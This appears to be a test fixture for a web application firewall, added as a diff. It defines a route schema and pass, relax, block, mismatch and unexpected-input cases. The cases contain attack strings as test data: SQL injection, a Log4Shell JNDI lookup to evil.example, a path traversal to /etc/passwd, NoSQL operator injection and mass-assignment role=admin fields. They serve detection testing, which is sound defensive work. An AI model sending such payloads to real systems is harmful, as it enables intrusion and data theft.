@@ -1,0 +1,665 @@
+{
+  "_comment": "Route schema reviews: a request to a route whose inputs init saved, after the general SQL and RCE check. pass: nothing found; relax: the general check's finding is cleared by the schema; block: the finding stands; mismatch: a typed input was sent with a value of another type. Run by aiwaf-rust, aiwaf-wasm (Node.js) and Java; path_cases are findings from the URL path, reviewed against the route's parameters.",
+  "manifest": {
+    "routes": {
+      "/comments": {
+        "view": "comments",
+        "inputs": {
+          "body": "text",
+          "post_id": "int"
+        },
+        "inputs_complete": true
+      },
+      "/search": {
+        "view": "search",
+        "inputs": {
+          "q": "text",
+          "page": "int"
+        },
+        "inputs_complete": true,
+        "injection_risks": [
+          {
+            "sink": "sql",
+            "input": "q",
+            "confidence": "high"
+          }
+        ]
+      },
+      "/notes": {
+        "view": "notes",
+        "inputs": {
+          "text": "text"
+        },
+        "inputs_complete": false
+      },
+      "/legacy": {
+        "view": "legacy",
+        "inputs": {
+          "text": "text"
+        },
+        "inputs_complete": true,
+        "injection_risks": [
+          {
+            "sink": "sql",
+            "input": "",
+            "confidence": "low"
+          }
+        ]
+      },
+      "/tokens/<id>": {
+        "view": "tokens",
+        "inputs": {
+          "token": "uuid",
+          "enabled": "bool",
+          "ratio": "float"
+        },
+        "inputs_complete": true
+      },
+      "/health": {
+        "view": "health"
+      },
+      "/posts/<slug>": {
+        "view": "post",
+        "inputs": {
+          "page": "int"
+        },
+        "inputs_complete": true
+      },
+      "/files/<path:name>": {
+        "view": "files",
+        "inputs": {},
+        "inputs_complete": true,
+        "injection_risks": [
+          {
+            "sink": "path",
+            "input": "name",
+            "confidence": "high"
+          }
+        ]
+      },
+      "/archive/<slug>": {
+        "view": "archive",
+        "inputs": {},
+        "inputs_complete": true,
+        "injection_risks": [
+          {
+            "sink": "sql",
+            "input": "",
+            "confidence": "low"
+          }
+        ]
+      },
+      "/orders/{order_id}": {
+        "view": "orders",
+        "inputs": {
+          "order_id": "int"
+        },
+        "inputs_complete": true
+      },
+      "/tickets/<uuid:ticket>": {
+        "view": "tickets",
+        "inputs": {},
+        "inputs_complete": true
+      },
+      "/articles": {
+        "view": "articles",
+        "methods": [
+          "GET",
+          "POST"
+        ],
+        "inputs": {
+          "q": "text",
+          "title": "text"
+        },
+        "inputs_complete": true,
+        "inputs_by_method": {
+          "GET": [
+            "q"
+          ],
+          "POST": [
+            "title"
+          ]
+        }
+      },
+      "/profile": {
+        "view": "profile",
+        "inputs": {
+          "user": "text",
+          "page": "int"
+        },
+        "inputs_complete": true,
+        "inputs_nested": {
+          "user": [
+            "name",
+            "email"
+          ]
+        }
+      },
+      "/legacy/import": {
+        "view": "legacy_import",
+        "inputs": {
+          "x": "text"
+        },
+        "inputs_complete": true
+      },
+      "/plans": {
+        "view": "plans",
+        "methods": [
+          "GET",
+          "POST"
+        ],
+        "inputs": {
+          "mode": "text",
+          "weeks": "int"
+        },
+        "inputs_complete": true,
+        "inputs_types_by_method": {
+          "POST": {
+            "mode": "int"
+          }
+        }
+      },
+      "/reports": {
+        "view": "reports",
+        "methods": [
+          "POST"
+        ],
+        "inputs": {
+          "limit": "text",
+          "since": "int"
+        },
+        "inputs_complete": true,
+        "inputs_types_by_location": {
+          "POST": {
+            "query": {
+              "limit": "int"
+            },
+            "body": {
+              "limit": "text"
+            }
+          }
+        }
+      },
+      "/deep-orders": {
+        "view": "deep_orders",
+        "methods": [
+          "POST"
+        ],
+        "inputs": {
+          "customer": "text",
+          "lines": "text"
+        },
+        "inputs_complete": true,
+        "inputs_nested": {
+          "customer": [
+            "address",
+            "email"
+          ],
+          "customer.address": [
+            "city",
+            "zip"
+          ],
+          "lines[]": [
+            "qty",
+            "sku"
+          ]
+        }
+      }
+    }
+  },
+  "cases": [
+    {
+      "query": "",
+      "body": "{\"body\": \"use sleep(5) in the query\", \"post_id\": 7}",
+      "path": "/comments",
+      "expect": "relax"
+    },
+    {
+      "query": "",
+      "body": "body=we+dropped+tempdb&post_id=7",
+      "path": "/comments",
+      "expect": "relax"
+    },
+    {
+      "query": "body=char(65)%20is%20A",
+      "body": "",
+      "path": "/comments",
+      "expect": "relax"
+    },
+    {
+      "query": "",
+      "body": "{\"body\": \"1 OR 1=1\"}",
+      "path": "/comments",
+      "expect": "relax"
+    },
+    {
+      "query": "utm_note=1%20union%20select%20password%20from%20users",
+      "body": "",
+      "path": "/comments",
+      "expect": "relax"
+    },
+    {
+      "query": "",
+      "body": "{\"body\": \"admin' OR '1'='1\"}",
+      "path": "/comments",
+      "expect": "block"
+    },
+    {
+      "query": "",
+      "body": "{\"body\": \"${jndi:ldap://evil.example/a}\"}",
+      "path": "/comments",
+      "expect": "block"
+    },
+    {
+      "query": "",
+      "body": "{\"body\": \"use sleep(5)\", \"extra\": \"x' OR 'a'='a\"}",
+      "path": "/comments",
+      "expect": "block"
+    },
+    {
+      "query": "",
+      "body": "{\"body\": \"hello\", \"post_id\": \"7 OR 1=1\"}",
+      "path": "/comments",
+      "expect": "mismatch",
+      "input": "post_id"
+    },
+    {
+      "query": "post_id=abc",
+      "body": "",
+      "path": "/comments",
+      "expect": "mismatch",
+      "input": "post_id"
+    },
+    {
+      "query": "",
+      "body": "{\"body\": \"hello\", \"post_id\": \"42\"}",
+      "path": "/comments",
+      "expect": "pass"
+    },
+    {
+      "query": "token=0f8fad5b-d9cb-469f-a165-70867728950e&enabled=true&ratio=0.5",
+      "body": "",
+      "path": "/tokens/5",
+      "expect": "pass"
+    },
+    {
+      "query": "token=0f8fad5bd9cb469fa16570867728950e&enabled=on&ratio=-1e3",
+      "body": "",
+      "path": "/tokens/5",
+      "expect": "pass"
+    },
+    {
+      "query": "token=../../etc/passwd",
+      "body": "",
+      "path": "/tokens/5",
+      "expect": "mismatch",
+      "input": "token"
+    },
+    {
+      "query": "",
+      "body": "{\"enabled\": \"maybe\"}",
+      "path": "/tokens/5",
+      "expect": "mismatch",
+      "input": "enabled"
+    },
+    {
+      "query": "",
+      "body": "{\"ratio\": {\"$gt\": 0}}",
+      "path": "/tokens/5",
+      "expect": "mismatch",
+      "input": "ratio"
+    },
+    {
+      "query": "",
+      "body": "{\"ratio\": [1, 2.5], \"enabled\": false}",
+      "path": "/tokens/5",
+      "expect": "pass"
+    },
+    {
+      "query": "q=1%20OR%201%3D1",
+      "body": "",
+      "path": "/search",
+      "expect": "block"
+    },
+    {
+      "query": "q=shoes&page=2",
+      "body": "",
+      "path": "/search",
+      "expect": "pass"
+    },
+    {
+      "query": "page=2%20OR%201%3D1",
+      "body": "",
+      "path": "/search",
+      "expect": "mismatch",
+      "input": "page"
+    },
+    {
+      "query": "",
+      "body": "{\"text\": \"use sleep(5) in the query\"}",
+      "path": "/notes",
+      "expect": "block"
+    },
+    {
+      "query": "",
+      "body": "{\"text\": \"use sleep(5) in the query\"}",
+      "path": "/legacy",
+      "expect": "block"
+    },
+    {
+      "query": "",
+      "body": "<c>use sleep(5) in the query</c>",
+      "path": "/comments",
+      "expect": "block"
+    },
+    {
+      "query": "",
+      "body": "{\"body\": \"use sleep(5) in the query\"}",
+      "path": "/health",
+      "expect": "block"
+    },
+    {
+      "query": "",
+      "body": "{\"body\": \"use sleep(5) in the query\"}",
+      "path": "/elsewhere",
+      "expect": "block"
+    }
+  ],
+  "path_cases": [
+    {
+      "path": "/posts/use-sleep(5)-in-queries",
+      "expect": "relax"
+    },
+    {
+      "path": "/posts/we%20dropped%20tempdb",
+      "expect": "relax"
+    },
+    {
+      "path": "/posts/1%20OR%201=1",
+      "expect": "relax"
+    },
+    {
+      "path": "/posts/x%27%20OR%20%271%27=%271",
+      "expect": "block"
+    },
+    {
+      "path": "/posts/hello",
+      "expect": "pass"
+    },
+    {
+      "path": "/files/1%20OR%201=1",
+      "expect": "block"
+    },
+    {
+      "path": "/archive/char(65)",
+      "expect": "block"
+    },
+    {
+      "path": "/orders/char(65)",
+      "expect": "mismatch",
+      "input": "order_id"
+    },
+    {
+      "path": "/orders/12",
+      "expect": "pass"
+    },
+    {
+      "path": "/tickets/char(65)",
+      "expect": "mismatch",
+      "input": "ticket"
+    },
+    {
+      "path": "/elsewhere/char(65)",
+      "expect": "block"
+    }
+  ],
+  "strict_cases": {
+    "_comment": "The same manifest with {\"strict_inputs\": {\"allow\": allow}} added: names a complete route never reads are unexpected. A case's method, when given, checks that method's own list (inputs_by_method). exempt: path prefixes strict inputs skip. Keys inside an object-valued input are checked when the route lists them (inputs_nested).",
+    "allow": [
+      "trace_*"
+    ],
+    "cases": [
+      {
+        "path": "/search",
+        "query": "q=books&debug=1",
+        "body": "",
+        "expect": "unexpected",
+        "input": "debug"
+      },
+      {
+        "path": "/search",
+        "query": "q=books&utm_source=mail&_=17&gclid=x",
+        "body": "",
+        "expect": "pass"
+      },
+      {
+        "path": "/search",
+        "query": "page=two&debug=1",
+        "body": "",
+        "expect": "mismatch",
+        "input": "page"
+      },
+      {
+        "path": "/comments",
+        "query": "",
+        "body": "{\"body\": \"hi\", \"post_id\": 7, \"role\": \"admin\"}",
+        "expect": "unexpected",
+        "input": "role"
+      },
+      {
+        "path": "/comments",
+        "query": "",
+        "body": "body=hi&post_id=7&trace_id=4&csrfmiddlewaretoken=t",
+        "expect": "pass"
+      },
+      {
+        "path": "/notes",
+        "query": "anything=1",
+        "body": "",
+        "expect": "pass"
+      },
+      {
+        "path": "/health",
+        "query": "debug=1",
+        "body": "",
+        "expect": "pass"
+      },
+      {
+        "path": "/posts/hello",
+        "query": "page=2&sort=new",
+        "body": "",
+        "expect": "unexpected",
+        "input": "sort"
+      },
+      {
+        "path": "/comments",
+        "query": "",
+        "body": "--boundary\r\nContent-Disposition: form-data; name=\"role\"\r\n\r\nadmin\r\n--boundary--",
+        "expect": "unexpected",
+        "input": "role"
+      },
+      {
+        "path": "/articles",
+        "method": "GET",
+        "query": "q=news&title=x",
+        "body": "",
+        "expect": "unexpected",
+        "input": "title"
+      },
+      {
+        "path": "/articles",
+        "method": "HEAD",
+        "query": "title=x",
+        "body": "",
+        "expect": "unexpected",
+        "input": "title"
+      },
+      {
+        "path": "/articles",
+        "method": "GET",
+        "query": "q=news",
+        "body": "",
+        "expect": "pass"
+      },
+      {
+        "path": "/articles",
+        "method": "POST",
+        "query": "",
+        "body": "{\"title\": \"t\", \"q\": \"x\"}",
+        "expect": "unexpected",
+        "input": "q"
+      },
+      {
+        "path": "/articles",
+        "method": "PATCH",
+        "query": "q=1&title=2",
+        "body": "",
+        "expect": "pass"
+      },
+      {
+        "path": "/articles",
+        "query": "q=1&title=2",
+        "body": "",
+        "expect": "pass"
+      },
+      {
+        "path": "/profile",
+        "query": "",
+        "body": "{\"user\": {\"name\": \"a\", \"role\": \"admin\"}}",
+        "expect": "unexpected",
+        "input": "user.role"
+      },
+      {
+        "path": "/profile",
+        "query": "",
+        "body": "{\"user\": {\"name\": \"a\", \"email\": \"e\"}, \"page\": 2}",
+        "expect": "pass"
+      },
+      {
+        "path": "/profile",
+        "query": "",
+        "body": "{\"user\": \"plain text\"}",
+        "expect": "pass"
+      },
+      {
+        "path": "/profile",
+        "query": "user%5Bname%5D=a&user[role]=b",
+        "body": "",
+        "expect": "unexpected",
+        "input": "user.role"
+      },
+      {
+        "path": "/profile",
+        "query": "user[name]=a&user[email]=e",
+        "body": "",
+        "expect": "pass"
+      },
+      {
+        "path": "/profile",
+        "query": "",
+        "body": "--b\r\nContent-Disposition: form-data; name=\"page\"\r\n\r\n2\r\n--b\r\nContent-Disposition: form-data; name=\"avatar\"; filename=\"a.png\"\r\nContent-Type: image/png\r\n\r\nPNG\r\n--b--\r\n",
+        "expect": "unexpected",
+        "input": "avatar"
+      },
+      {
+        "path": "/profile",
+        "query": "",
+        "body": "--b\r\nContent-Disposition: form-data; name=\"page\"\r\n\r\ntwo\r\n--b--\r\n",
+        "expect": "mismatch",
+        "input": "page"
+      },
+      {
+        "path": "/legacy/import",
+        "query": "x=1&anything=2",
+        "body": "",
+        "expect": "pass"
+      },
+      {
+        "method": "POST",
+        "query": "",
+        "body": "{\"mode\": \"fast\"}",
+        "path": "/plans",
+        "expect": "mismatch",
+        "input": "mode"
+      },
+      {
+        "method": "POST",
+        "query": "",
+        "body": "{\"mode\": 2}",
+        "path": "/plans",
+        "expect": "pass"
+      },
+      {
+        "method": "GET",
+        "query": "mode=fast",
+        "body": "",
+        "path": "/plans",
+        "expect": "pass"
+      },
+      {
+        "method": "GET",
+        "query": "weeks=two",
+        "body": "",
+        "path": "/plans",
+        "expect": "mismatch",
+        "input": "weeks"
+      },
+      {
+        "method": "POST",
+        "query": "limit=5",
+        "body": "{\"limit\": \"all\"}",
+        "path": "/reports",
+        "expect": "pass"
+      },
+      {
+        "method": "POST",
+        "query": "limit=all",
+        "body": "{\"limit\": \"all\"}",
+        "path": "/reports",
+        "expect": "mismatch",
+        "input": "limit"
+      },
+      {
+        "method": "POST",
+        "query": "limit=5",
+        "body": "{\"limit\": 7}",
+        "path": "/reports",
+        "expect": "pass"
+      },
+      {
+        "method": "POST",
+        "query": "since=soon",
+        "body": "",
+        "path": "/reports",
+        "expect": "mismatch",
+        "input": "since"
+      },
+      {
+        "method": "POST",
+        "query": "",
+        "body": "{\"customer\": {\"email\": \"a@b.c\", \"address\": {\"city\": \"X\", \"zip\": \"1\"}}, \"lines\": [{\"sku\": \"s\", \"qty\": 1}]}",
+        "path": "/deep-orders",
+        "expect": "pass"
+      },
+      {
+        "method": "POST",
+        "query": "",
+        "body": "{\"customer\": {\"address\": {\"city\": \"X\", \"role\": \"admin\"}}}",
+        "path": "/deep-orders",
+        "expect": "unexpected",
+        "input": "customer.address.role"
+      },
+      {
+        "method": "POST",
+        "query": "",
+        "body": "{\"lines\": [{\"sku\": \"s\"}, {\"sku\": \"t\", \"price\": 0}]}",
+        "path": "/deep-orders",
+        "expect": "unexpected",
+        "input": "lines[].price"
+      }
+    ],
+    "exempt": [
+      "/legacy/"
+    ]
+  }
+}
